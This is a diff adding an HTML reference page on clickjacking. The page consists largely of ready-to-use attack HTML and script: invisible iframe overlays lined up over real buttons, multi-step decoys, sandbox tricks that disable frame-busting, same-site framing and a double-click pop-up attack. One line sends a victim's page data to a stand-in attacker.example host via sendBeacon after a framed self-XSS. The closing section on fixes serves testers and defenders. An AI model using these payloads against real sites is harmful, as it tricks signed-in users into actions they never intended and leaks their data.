@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Clickjacking — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Click<span>jacking</span></div>
+  <span class="tag">Clickjacking reference · somebody else&#x27;s hand on your button</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Clickjacking — Reference</h1>
+    <div class="sub">The page is real, the session is real, the token is real. Only the person pressing does not know what they press</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing <strong>clickjacking</strong> (UI redressing): getting a signed-in person to press a button of the target site without knowing it. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Pick the action: one press that is worth something (grant, approve, delete, share, allow).</span><span class="ln">2. Can the page of that button be framed? Read the headers of that page, not of the home page.</span><span class="ln">3. Inside a frame of another site, does it come out signed in? That depends on the cookie.</span><span class="ln">4. Line it up: where is the middle of the button? Decoy under it, frame over it, opacity 0.</span><span class="ln">5. More than a press? Fill fields from the address, add a decoy for each step.</span><span class="ln">6. Refused or signed out in a frame? Another route, a page of the same site, or no frame at all.</span><span class="ln">7. Deliver it: the victim has to be signed in and has to press.</span></code></pre>
+<p>A token against CSRF does not help here. The form is sent by the real page, from the real session, with the real token: the only thing missing is the person's intention.</p>
+<h1 id="headers">Can it be framed?</h1>
+<pre><code><span class="ln"><span class="c-cmt"># the headers of the page that has the button, with a session</span></span><span class="ln">curl -s -o /dev/null -D - -b 'session=...' https://target.example/account/delete | grep -iE '^(x-frame-options|content-security-policy)'</span></code></pre>
+<table>
+<thead><tr><th>The answer carries</th><th>Can another site frame it?</th></tr></thead>
+<tbody>
+<tr><td>Nothing</td><td><strong>Yes</strong></td></tr>
+<tr><td><code>X-Frame-Options: DENY</code></td><td>No</td></tr>
+<tr><td><code>X-Frame-Options: SAMEORIGIN</code></td><td>Only pages of the same origin</td></tr>
+<tr><td><code>X-Frame-Options: ALLOW-FROM https://…</code>, <code>ALLOWALL</code> or any other value</td><td><strong>Yes</strong>: browsers dropped ALLOW-FROM and ignore what they do not understand</td></tr>
+<tr><td><code>Content-Security-Policy: frame-ancestors 'none'</code></td><td>No</td></tr>
+<tr><td><code>frame-ancestors 'self'</code></td><td>Only the same origin</td></tr>
+<tr><td><code>frame-ancestors https://*.example.com</code></td><td>From any of those hosts: one XSS or one upload on a subdomain is enough</td></tr>
+<tr><td>Both headers, and they disagree</td><td><code>frame-ancestors</code> wins where it is supported: <code>DENY</code> with <code>frame-ancestors *</code> is framable</td></tr>
+<tr><td>Either of them in a <code>&lt;meta&gt;</code> tag, or <code>Content-Security-Policy-Report-Only</code></td><td><strong>Yes</strong>: neither is enforced</td></tr>
+<tr><td><code>default-src</code>, <code>frame-src</code>, <code>Cross-Origin-Opener-Policy</code>, <code>Cross-Origin-Resource-Policy</code></td><td><strong>Yes</strong>: none of them is about who frames the page</td></tr>
+</tbody>
+</table>
+<p>Headers are set route by route. Check every way of reaching the same form: the mobile site, the print view, an old path, an API-style page, the page after a redirect, error pages.</p>
+<pre><code><span class="ln">&lt;!-- the quickest test: save, open while signed in --&gt;</span><span class="ln">&lt;iframe src="https://target.example/account/delete" width="900" height="600"&gt;&lt;/iframe&gt;</span></code></pre>
+<h1 id="does-it-come-out-signed-in">Does it come out signed in?</h1>
+<p>A frame of another site is a cross-site request. Whether the session travels depends on the cookie.</p>
+<table>
+<thead><tr><th>The framing page is on</th><th><code>SameSite=None; Secure</code></th><th>no SameSite, <code>Lax</code> or <code>Strict</code></th></tr></thead>
+<tbody>
+<tr><td>Another site</td><td>Sent in Chromium. Firefox and Safari keep third-party cookies apart</td><td>Not sent: the frame shows the sign-in page</td></tr>
+<tr><td>The same site: another subdomain, another port</td><td>Sent</td><td>Sent</td></tr>
+</tbody>
+</table>
+<p>So a <code>Lax</code> cookie stops a frame from elsewhere, and does nothing against a page of the same site that the attacker controls: an upload, user HTML, a forgotten subdomain, an XSS.</p>
+<h1 id="overlay">One click</h1>
+<pre><code><span class="ln">&lt;!doctype html&gt;</span><span class="ln">&lt;style&gt;</span><span class="ln">  body   { margin: 0 }</span><span class="ln">  iframe { position: absolute; left: 0; top: 0; width: 900px; height: 600px; border: 0; opacity: 0; z-index: 2 }</span><span class="ln">  button { position: absolute; left: 317px; top: 282px; transform: translate(-50%, -50%); z-index: 1 }</span><span class="ln">&lt;/style&gt;</span><span class="ln">&lt;button&gt;Click me&lt;/button&gt;</span><span class="ln">&lt;iframe src="https://target.example/keys/lend?to=me" scrolling="no"&gt;&lt;/iframe&gt;</span></code></pre>
+<p>The decoy is below and the frame above: the press goes to the frame. While lining it up, use <code>opacity: .4</code>; to deliver it, <code>0</code>. The two numbers are the middle of the real button inside its page.</p>
+<pre><code><span class="ln"><span class="c-cmt">// in the console of the target page: the middle of every button</span></span><span class="ln">[...document.querySelectorAll('button, input[type=submit], a')].map(b =&gt; { const r = b.getBoundingClientRect();</span><span class="ln">  return [b.innerText || b.value, Math.round(r.left + r.width / 2), Math.round(r.top + r.height / 2)] })</span></code></pre>
+<p>The page inside the frame is laid out for the width of the frame, not of the window: measure with a window as wide as the frame, or measure inside the frame itself.</p>
+<table>
+<thead><tr><th>Variant</th><th>How</th></tr></thead>
+<tbody>
+<tr><td>The decoy on top</td><td>Cover the frame with your own layer and give it <code>pointer-events: none</code>: the press passes through, and the frame can stay opaque</td></tr>
+<tr><td>Only the button shows</td><td>A small box with <code>overflow: hidden</code> and the frame shifted inside it: the victim sees the real button and nothing around it</td></tr>
+<tr><td>Burp</td><td>*Burp Clickbandit* records the clicks on the real page and writes the HTML</td></tr>
+</tbody>
+</table>
+<h1 id="prefill">Fields that have to be filled</h1>
+<p>A press is all the victim gives. Whatever has to be typed must already be there.</p>
+<table>
+<thead><tr><th>Where the value comes from</th><th>Try</th></tr></thead>
+<tbody>
+<tr><td>The address</td><td><code>?email=me@example.org</code>, the name of the field, its <code>id</code>, names seen in the page's script, <code>#email=…</code></td></tr>
+<tr><td>What was saved last</td><td>Set it first by another road: a draft, an invitation, a profile field</td></tr>
+<tr><td>Nowhere</td><td>Drag and drop of text into the frame (Firefox only), or another action</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">&lt;iframe src="https://target.example/profile/email?email=me@example.org"&gt;&lt;/iframe&gt;</span></code></pre>
+<h1 id="steps">More than one click</h1>
+<p>Confirmations move the second button on purpose, often putting Cancel where the first one was. One decoy for each step, pressed in order.</p>
+<pre><code><span class="ln">&lt;button style="left:302px;top:282px"&gt;Click me first&lt;/button&gt;</span><span class="ln">&lt;button style="left:638px;top:362px"&gt;Click me next&lt;/button&gt;</span><span class="ln">&lt;iframe src="https://target.example/claims/approve?id=7" scrolling="no"&gt;&lt;/iframe&gt;</span></code></pre>
+<pre><code><span class="ln">&lt;!-- one decoy that moves: the page loses focus when the frame is pressed --&gt;</span><span class="ln">&lt;script&gt;</span><span class="ln">onblur = () =&gt; setTimeout(() =&gt; { decoy.style.left = '638px'; decoy.style.top = '362px'; decoy.textContent = 'Click again' }, 700)</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<p>Measure the second position with the confirmation open.</p>
+<h1 id="buster">When the page defends itself with a script</h1>
+<table>
+<thead><tr><th>What the page does when framed</th><th>The frame</th></tr></thead>
+<tbody>
+<tr><td>Leaves: <code>top.location = self.location</code></td><td><code>sandbox="allow-forms allow-same-origin"</code>: no scripts, so it never runs</td></tr>
+<tr><td>Empties itself, or hides its content</td><td>The same</td></tr>
+<tr><td>Leaves, and the button needs JavaScript</td><td><code>sandbox="allow-forms allow-scripts allow-same-origin"</code>: scripts run, moving the top window is not allowed</td></tr>
+<tr><td>Is hidden by CSS and only shown by a script when it is on top</td><td>Nothing to do with a frame: see the double click</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">&lt;iframe sandbox="allow-forms allow-same-origin" src="https://target.example/roles?member=me"&gt;&lt;/iframe&gt;</span></code></pre>
+<p>Keep <code>allow-same-origin</code>: without it the page runs as a nameless origin, and its cookies and its token checks may not survive. Browsers already stop a frame of another site from moving the top window without a click of its own.</p>
+<h1 id="aim">When nobody knows where the click will land</h1>
+<pre><code><span class="ln">&lt;!-- the button, thirty times as large, centred on the window --&gt;</span><span class="ln">&lt;style&gt;</span><span class="ln">  html, body { margin: 0; height: 100%; overflow: hidden }</span><span class="ln">  iframe { position: fixed; left: 0; top: 0; width: 900px; height: 600px; border: 0; opacity: 0; transform-origin: 0 0;</span><span class="ln">           transform: translate(calc(50vw - 30 * 302px), calc(50vh - 30 * 282px)) scale(30) }</span><span class="ln">&lt;/style&gt;</span><span class="ln">&lt;h1&gt;Tap anywhere to continue&lt;/h1&gt;</span><span class="ln">&lt;iframe src="https://target.example/bookings/approve?id=7" scrolling="no"&gt;&lt;/iframe&gt;</span></code></pre>
+<pre><code><span class="ln">&lt;!-- the button follows the mouse: only a small circle of the frame is alive --&gt;</span><span class="ln">&lt;style&gt;</span><span class="ln">  iframe { position: absolute; width: 900px; height: 600px; border: 0; opacity: 0; clip-path: circle(14px at 302px 282px) }</span><span class="ln">&lt;/style&gt;</span><span class="ln">&lt;iframe id="f" src="https://target.example/bookings/approve?id=7"&gt;&lt;/iframe&gt;</span><span class="ln">&lt;script&gt;onmousemove = e =&gt; { f.style.left = e.pageX - 302 + 'px'; f.style.top = e.pageY - 282 + 'px' }&lt;/script&gt;</span></code></pre>
+<p>Chromium discards a click on a frame of another site that has just moved, so the following frame needs the mouse to rest for a moment. The scaled frame does not move.</p>
+<h1 id="same-site">Framed from the same site</h1>
+<p><code>SAMEORIGIN</code>, <code>frame-ancestors 'self'</code> and a <code>Lax</code> or <code>Strict</code> cookie all ask one question: is the page around the frame ours? A page of the same origin that the attacker writes answers yes to all three.</p>
+<table>
+<thead><tr><th>Where such a page comes from</th><th>Notes</th></tr></thead>
+<tbody>
+<tr><td>A feature that shows the user's HTML (notices, profiles, templates, help pages)</td><td>Scripts are usually off. A frame, a button and a style sheet are not scripts</td></tr>
+<tr><td>A file upload served from the same origin: <code>.html</code>, <code>.svg</code></td><td></td></tr>
+<tr><td>An HTML injection too limited for XSS</td><td>Often enough for a frame and a decoy</td></tr>
+<tr><td>Any XSS on the origin</td><td>Then the click is not needed</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">&lt;style&gt;</span><span class="ln">  .f { position: fixed; left: 0; top: 0; width: 900px; height: 600px; border: 0; opacity: 0; z-index: 20 }</span><span class="ln">  .b { position: fixed; left: 292px; top: 282px; transform: translate(-50%, -50%); z-index: 10 }</span><span class="ln">&lt;/style&gt;</span><span class="ln">&lt;button class="b"&gt;Click me&lt;/button&gt;</span><span class="ln">&lt;iframe class="f" src="/office/observers?add=me"&gt;&lt;/iframe&gt;</span></code></pre>
+<p>The victim has to land on that page: a link is enough, or a page of yours that sends them on.</p>
+<h1 id="script">A click that ends in script</h1>
+<p>A self-XSS, one that only fires when the victim fills a form and presses its button, is not worth much alone. Framed, with the form filled from the address, the press is the victim's.</p>
+<pre><code><span class="ln">&lt;iframe src="https://box.example/?name=%3Cimg%20src%3Dx%20onerror%3D...%3E&amp;message=hi"&gt;&lt;/iframe&gt;</span></code></pre>
+<pre><code><span class="ln"><span class="c-cmt">// what the handler can do: it runs as the framed site, with the victim's session</span></span><span class="ln">fetch('/mine').then(r =&gt; r.text()).then(t =&gt; navigator.sendBeacon('https://attacker.example/c', t))</span></code></pre>
+<p>No sandbox this time: the script has to run. Encode the payload for the address (<code>+</code> as <code>%2b</code>, <code>&amp;</code> as <code>%26</code>).</p>
+<h1 id="double">No frame: the double click</h1>
+<p>When the page cannot be framed at all, it can still be opened in a window of its own, and a top-level visit carries <code>Lax</code> cookies. The victim double-clicks on a small window of the attacker's that lies over the real button. The first press closes that window; the second lands on the page underneath.</p>
+<pre><code><span class="ln">&lt;!-- page one. X, Y: the middle of the real button in its page --&gt;</span><span class="ln">&lt;button onclick="go()"&gt;Click to open it&lt;/button&gt;</span><span class="ln">&lt;script&gt;</span><span class="ln">const X = 300, Y = 282;</span><span class="ln">function go() {</span><span class="ln">  const bars = outerHeight - innerHeight;              // what this window has above its page</span><span class="ln">  open('two.html', 'w', 'width=300,height=200,left=' + (screenX + X - 150) + ',top=' + (screenY + bars + Y - 100 - 60));</span><span class="ln">  location = 'https://target.example/office/delegate?to=me';</span><span class="ln">}</span><span class="ln">&lt;/script&gt;</span></code></pre>
+<pre><code><span class="ln">&lt;!-- two.html: one big button. mousedown, not click: the window has to go before the second press --&gt;</span><span class="ln">&lt;style&gt;body { margin: 0 } button { width: 100%; height: 100vh }&lt;/style&gt;</span><span class="ln">&lt;button onmousedown="window.close()"&gt;Click twice to confirm&lt;/button&gt;</span></code></pre>
+<p>The 60 is the title and address bar of the pop-up itself. <code>X-Frame-Options</code>, <code>frame-ancestors</code> and <code>SameSite=Lax</code> do not see any of this. <code>SameSite=Strict</code> does stop it: the page opens signed out.</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<table>
+<thead><tr><th>Finding</th><th>Fix</th></tr></thead>
+<tbody>
+<tr><td>The page can be framed</td><td><code>Content-Security-Policy: frame-ancestors 'none'</code> (or <code>'self'</code>), plus <code>X-Frame-Options: DENY</code> for old browsers, on every response</td></tr>
+<tr><td>A header on some routes only</td><td>Set it in one place for the whole application, not page by page</td></tr>
+<tr><td><code>ALLOW-FROM</code>, a <code>&lt;meta&gt;</code> tag, Report-Only</td><td>Replace with <code>frame-ancestors</code> in a real header</td></tr>
+<tr><td>A frame-busting script</td><td>Not a defence: a sandboxed frame switches it off</td></tr>
+<tr><td><code>SameSite=None</code> on the session</td><td><code>Lax</code> or <code>Strict</code> unless the site really is embedded elsewhere</td></tr>
+<tr><td>User HTML on the same origin</td><td>Serve it from another origin, or forbid frames in it with <code>frame-src 'none'</code></td></tr>
+<tr><td>A dangerous action in one press</td><td>Ask for the password or a typed word. A second button is one more decoy</td></tr>
+<tr><td>Double click</td><td>Keep the button disabled until the pointer has moved or a moment has passed on the page</td></tr>
+</tbody>
+</table>
+<p>In a report, name the action, show the headers of its page and attach the HTML: a frame at <code>opacity: .4</code> over the decoy makes the point in one screenshot.</p>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
